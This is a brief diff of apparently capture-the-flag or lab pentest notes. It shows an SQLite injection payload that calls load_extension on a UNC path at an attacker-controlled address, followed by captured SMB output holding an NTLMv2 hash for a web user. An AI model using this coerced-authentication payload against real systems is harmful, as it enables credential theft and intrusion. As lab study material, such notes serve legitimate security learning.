@@ -240,7 +240,7 @@ https://hacktricks.wiki/en/pentesting-web/sql-injection/sqlite-injection.html
 I can dump hashes from one table but none crack sadly
 
 ```python
-SELECT load_extension('\\10.10.14.183\test','DllMain')
+SELECT load_extension('\\10.10.14.183\test','DllMain');
 
 [SMB] NTLMv2-SSP Client   : 10.129.244.81
 [SMB] NTLMv2-SSP Username : ELOQUIA\web
